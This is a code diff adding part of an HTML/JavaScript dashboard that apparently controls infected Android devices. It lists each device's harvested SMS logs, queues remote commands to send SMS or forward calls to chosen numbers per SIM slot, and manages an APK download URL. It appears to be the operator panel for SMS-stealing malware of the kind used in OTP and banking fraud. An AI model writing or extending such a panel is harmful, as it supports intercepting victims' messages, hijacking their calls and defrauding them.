+                btn.disabled = false;
+                btn.innerText = "Send SMS";
+                alert("Error: " + err.message);
+            });
+        }
+
+        function renderCommandHistory() {
+            if (!currentViewedDeviceId || !allData[currentViewedDeviceId]) return;
+            const dev = allData[currentViewedDeviceId];
+            
+            let items = [];
+            if (dev.command && dev.command.forward_number) {
+                items.push({ type: 'call', data: dev.command });
+            }
+            if (dev.sms_command && dev.sms_command.phone_number) {
+                items.push({ type: 'sms', data: dev.sms_command });
+            }
+            
+            items.sort((a, b) => (b.data.created_at || 0) - (a.data.created_at || 0));
+            
+            let html = '';
+            items.forEach(item => {
+                const d = item.data;
+                const status = d.status || 'pending';
+                const timeStr = d.executed_at ? formatTime(d.executed_at) : (d.created_at ? formatTime(d.created_at) : 'Just now');
+                
+                if (item.type === 'call') {
+                    html += `
+                        <div class="history-card ${status}">
+                            <div class="h-title">📞 Call Forward to ${d.forward_number}</div>
+                            <div class="h-sub">SIM Slot: ${d.sim_slot == 0 ? 'SIM 1' : 'SIM 2'}</div>
+                            <div class="h-status">${status.toUpperCase()} ${timeStr}</div>
+                        </div>
+                    `;
+                } else {
+                    html += `
+                        <div class="history-card ${status}">
+                            <div class="h-title">💬 SMS to ${d.phone_number}</div>
+                            <div class="h-sub">Msg: ${d.message.length > 30 ? d.message.substring(0,30)+'...' : d.message}</div>
+                            <div class="h-status">${status.toUpperCase()} ${timeStr}</div>
+                        </div>
+                    `;
+                }
+            });
+            
+            if (!html) {
+                html = '<div class="empty-state" style="padding: 25px 20px; margin-top: 0; border:none; background: transparent;"><p style="font-size: 14px; color:#94a3b8;">No commands sent yet</p></div>';
+            }
+            
+            const container = document.getElementById('commandHistory');
+            if (container.innerHTML !== html) {
+                container.innerHTML = html;
+                lastHistoryHtml = html;
+            }
+        }
+
+        function goBack() {
+            window.history.back(); 
+        }
+
+        window.addEventListener('popstate', (event) => {
+            const listView = document.getElementById('listView');
+            const detailView = document.getElementById('detailView');
+            const ccView = document.getElementById('commandCenterView');
+            const sv = document.getElementById('settingsView');
+            
+            listView.classList.add('hidden');
+            detailView.classList.add('hidden');
+            ccView.classList.add('hidden');
+            sv.classList.add('hidden');
+            
+            if (!event.state || event.state.page === 'list') {
+                currentViewedDeviceId = null;
+                listView.classList.remove('hidden');
+                listView.classList.add('view-animate-left');
+                renderList();
+            } else if (event.state.page === 'detail') {
+                currentViewedDeviceId = event.state.deviceId;
+                currentSmsLimit = 20;
+                detailView.classList.remove('hidden');
+                detailView.classList.add('view-animate-left');
+                renderDetailData(currentViewedDeviceId);
+            } else if (event.state.page === 'command') {
+                currentViewedDeviceId = event.state.deviceId;
+                ccView.classList.remove('hidden');
+                ccView.classList.add('view-animate-left');
+                renderCommandHistory();
+            } else if (event.state.page === 'settings') {
+                sv.classList.remove('hidden');
+                sv.classList.add('view-animate-left');
+                loadApkUrl();
+            }
+        });
+
+        setInterval(() => {
+            if (Object.keys(allData).length === 0) return;
+            renderList();
+            if (currentViewedDeviceId && allData[currentViewedDeviceId]) {
+                if (!document.getElementById('detailView').classList.contains('hidden')) {
+                    renderDetailData(currentViewedDeviceId);
+                } else if (!document.getElementById('commandCenterView').classList.contains('hidden')) {
+                    renderCommandHistory();
+                }
+            }
+        }, 2000);
+
+        // 🆕 SCROLL FIX — rAF throttle (passive) — page freeze/jump nahi hoga
+        let scrollTick = false;
+        window.addEventListener('scroll', () => {
+            if (scrollTick) return;
+            scrollTick = true;
+            requestAnimationFrame(() => {
+                scrollTick = false;
+
+                if (document.getElementById('detailView').classList.contains('hidden')) return;
+                if (isFetchingMore) return;
+
+                if ((window.innerHeight + window.scrollY) >= document.body.offsetHeight - 300) {
+                    const dev = allData[currentViewedDeviceId];
+                    if (dev && dev.sms) {
+                        const totalSms = Object.keys(dev.sms).length;
+                        if (currentSmsLimit < totalSms) {
+                            isFetchingMore = true;
+                            currentSmsLimit += 20;
+                            renderDetailData(currentViewedDeviceId);
+                            setTimeout(() => { isFetchingMore = false; }, 200);
+                        }
+                    }
+                }
+            });
+        }, { passive: true });
+
+        let longPressTimer = null;
+        let startX = 0;
+        let startY = 0;
+
+        function setupLongPress(containerId, selector, onDelete) {
+            const container = document.getElementById(containerId);
+
+            container.addEventListener('touchstart', (e) => {
+                const targetEl = e.target.closest(selector);
+                if (!targetEl) return;
+
+                const touch = e.touches[0];
+                startX = touch.clientX;
+                startY = touch.clientY;
+
+                if (longPressTimer) clearTimeout(longPressTimer);
+
+                longPressTimer = setTimeout(() => {
+                    const selectedText = window.getSelection() ? window.getSelection().toString().trim() : '';
+                    if (selectedText.length > 0) return;
+
+                    blockClick = true;
+                    setTimeout(() => { blockClick = false; }, 400);
+
+                    if (navigator.vibrate) {
+                        try { navigator.vibrate(50); } catch(err) {}
+                    }
+
+                    onDelete(targetEl);
+                }, 550);
+            }, { passive: true });
+
+            container.addEventListener('touchmove', (e) => {
+                if (!longPressTimer) return;
+                const touch = e.touches[0];
+                const diffX = Math.abs(touch.clientX - startX);
+                const diffY = Math.abs(touch.clientY - startY);
+                if (diffX > 8 || diffY > 8) {
+                    clearTimeout(longPressTimer);
+                    longPressTimer = null;
+                }
+            }, { passive: true });
+
+            container.addEventListener('touchend', () => {
+                if (longPressTimer) {
+                    clearTimeout(longPressTimer);
+                    longPressTimer = null;
+                }
+            });
+
+            container.addEventListener('touchcancel', () => {
+                if (longPressTimer) {
+                    clearTimeout(longPressTimer);
+                    longPressTimer = null;
+                }
+            });
+        }
+
+        setupLongPress('deviceContainer', '.card', (card) => {
+            const deviceId = card.getAttribute('data-device-id');
+            if (!deviceId) return;
+            if (confirm(`Delete device "${deviceId}"?`)) {
+                db.child(deviceId).remove();
+            }
+        });
+
+        setupLongPress('smsList', '.log-box', (box) => {
+            const smsKey = box.getAttribute('data-sms-key');
+            if (!smsKey || !currentViewedDeviceId) return;
+            if (confirm("Delete this SMS log?")) {
+                db.child(currentViewedDeviceId).child('sms').child(smsKey).remove();
+            }
+        });
+    </script>
+</body>
+</html>
